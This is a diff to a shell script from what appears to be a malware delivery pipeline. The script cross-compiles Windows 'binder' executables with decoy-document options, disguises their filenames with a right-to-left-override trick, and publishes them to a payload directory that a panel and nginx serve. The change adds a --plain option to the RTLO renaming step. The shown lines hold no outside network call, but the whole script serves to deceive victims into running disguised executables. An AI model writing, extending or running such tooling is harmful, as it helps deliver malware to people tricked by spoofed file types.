@@ -27,7 +27,7 @@ INC="$SYSROOT/include"
 LIB="$SYSROOT/lib/x86_64-unknown-windows-msvc"
 TRIPLE="x86_64-pc-windows-msvc"
 
-TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""; FETCH=0
+TYPE="pdf"; DECOY=""; NAME=""; PAD=""; BUILD_ID=""; FETCH=0; PLAIN=0
 while [[ $# -gt 0 ]]; do
     case "$1" in
         --type) TYPE="$2"; shift 2;;
@@ -36,6 +36,7 @@ while [[ $# -gt 0 ]]; do
         --build) BUILD_ID="$2"; shift 2;;
         --pad) PAD="$2"; shift 2;;
         --fetch) FETCH=1; shift;;
+        --plain) PLAIN=1; shift;;
         *) echo "[!] unknown arg $1" >&2; exit 1;;
     esac
 done
@@ -140,21 +141,23 @@ fi
 
 # 6. RTLO rename + publish.
 mkdir -p "/srv/payload/$BUILD_ID/binders"
-python3 tools/rtlo_name.py --move  \
+RTLO_ARGS=()
+[[ "$PLAIN" == "1" ]] && RTLO_ARGS=(--plain)
+python3 tools/rtlo_name.py --move ${RTLO_ARGS[@]} \
     --file "$OUT/binders/binder_$BUILD_ID.exe" \
     --name "$NAME"
 
 # Publish: the renamed file sits in out/binders after the move — push it to
 # the build's public binders dir where the panel and nginx serve it from.
 # Publish exactly the file this run produced.
-FINAL="$(python3 tools/rtlo_name.py --print-name --name "$NAME" )"
+FINAL="$(python3 tools/rtlo_name.py --print-name ${RTLO_ARGS[@]} --name "$NAME" )"
 if [[ ! -f "$OUT/binders/$FINAL" ]]; then
     echo "[!] packaging failed - expected $FINAL after RTLO rename" >&2
     exit 1
 fi
 cp -f "$OUT/binders/$FINAL" "/srv/payload/$BUILD_ID/binders/"
 
-RENDERED="$(python3 tools/rtlo_name.py --render-only --name "$NAME"  2>/dev/null || true)"
+RENDERED="$(python3 tools/rtlo_name.py --render-only ${RTLO_ARGS[@]} --name "$NAME"  2>/dev/null || true)"
 
 echo "[+] binder published: /srv/payload/$BUILD_ID/binders/$FINAL"
 echo "    renders as: $RENDERED"
